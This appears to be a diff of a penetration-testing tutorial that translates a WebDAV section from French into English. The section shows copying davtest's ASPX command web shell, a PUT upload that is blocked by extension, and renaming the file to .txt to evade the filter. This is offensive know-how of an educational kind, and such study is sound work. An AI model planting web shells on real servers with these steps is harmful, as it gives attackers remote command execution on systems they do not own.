@@ -109,7 +109,7 @@ Try to upload the file with the PUT command:
 
 <figure><img src="../../../.gitbook/assets/image (878).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### **Upload d’une WebShell**
+### **Web Shell Upload**
 
 Copy a pre-existing WebShell ASPX:
 
@@ -117,7 +117,7 @@ Copy a pre-existing WebShell ASPX:
 cp /usr/share/davtest/backdoors/aspx_cmd.aspx .
 ```
 
-Essayez de l’uploader directement :
+Try uploading it directly:
 
 ```powershell
 put aspx_cmd.aspx
@@ -127,7 +127,7 @@ Result: Failed (server blocks files with.aspx extension).
 
 <figure><img src="../../../.gitbook/assets/image (880).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Changez l’extension en **.txt** :
+Change the extension to **.txt**:
 
 ```bash
 mv aspx_cmd.aspx cmd.txt
